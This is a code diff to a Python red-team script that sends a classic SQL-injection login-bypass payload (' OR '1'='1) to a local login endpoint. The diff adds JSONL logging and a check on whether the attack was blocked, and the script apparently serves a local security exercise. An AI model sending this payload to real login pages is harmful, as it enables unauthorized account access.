@@ -1,14 +1,94 @@
+import json
+import os
+import uuid
+from datetime import datetime, timezone
+from pathlib import Path
+
 import requests
 
-def attack_sql_injection():
-    url = "http://localhost:5000/login"
+DEFAULT_RED_LOG = Path(__file__).resolve().parent.parent / "logs" / "red.jsonl"
+SCHEMA_VERSION = "1.0.0"
+
+
+def iso_now() -> str:
+    return datetime.now(timezone.utc).isoformat()
+
+
+def resolve_red_log_path() -> Path:
+    return Path(os.getenv("RED_LOG", str(DEFAULT_RED_LOG)))
+
+
+def append_jsonl(path: Path, payload: dict):
+    path.parent.mkdir(parents=True, exist_ok=True)
+    with path.open("a", encoding="utf-8") as handle:
+        handle.write(json.dumps(payload, ensure_ascii=False) + "\n")
+
+
+def log_red_event(event: str, **fields):
+    payload = {
+        "schema_version": SCHEMA_VERSION,
+        "event": event,
+        "ts": iso_now(),
+        "run_id": os.getenv("RUN_ID"),
+    }
+    payload.update(fields)
+    append_jsonl(resolve_red_log_path(), payload)
+
+
+def attack_sql_injection(base_url: str | None = None) -> dict:
+    base_url = (base_url or os.getenv("BASE_URL", "http://127.0.0.1:5000")).rstrip("/")
+    url = f"{base_url}/login"
+    request_id = uuid.uuid4().hex
     payload = {
         "username": "admin",
-        "password": "' OR '1'='1"
+        "password": "' OR '1'='1",
     }
-    response = requests.post(url, data=payload)
-    print(f"[RED] Status: {response.status_code}")
-    print(f"[RED] Response: {response.text}")
+
+    log_red_event(
+        "RED_ATTACK_ATTEMPT",
+        request_id=request_id,
+        ip="127.0.0.1",
+        username=payload["username"],
+        target=url,
+        attack="SQLI_LOGIN_BYPASS",
+        payload_signature="classic_or_true",
+        result="ATTEMPT",
+    )
+
+    try:
+        response = requests.post(
+            url,
+            data=payload,
+            headers={"X-Request-ID": request_id},
+            timeout=5,
+        )
+    except requests.RequestException as exc:
+        result = {
+            "request_id": request_id,
+            "status_code": None,
+            "response": "",
+            "error": str(exc),
+            "result": "ERROR",
+            "attack_blocked": None,
+        }
+        log_red_event("RED_ATTACK_RESULT", **result)
+        return result
+
+    result = {
+        "request_id": request_id,
+        "status_code": response.status_code,
+        "response": response.text,
+        "error": "",
+        "result": "BLOCKED" if response.status_code == 401 else "POTENTIALLY_SUCCESSFUL",
+        "attack_blocked": response.status_code == 401,
+    }
+    log_red_event("RED_ATTACK_RESULT", **result)
+    return result
+
 
 if __name__ == "__main__":
-    attack_sql_injection()
+    attack_result = attack_sql_injection()
+    print(json.dumps(attack_result, ensure_ascii=False))
+
+    if attack_result.get("status_code") is None:
+        raise SystemExit(1)
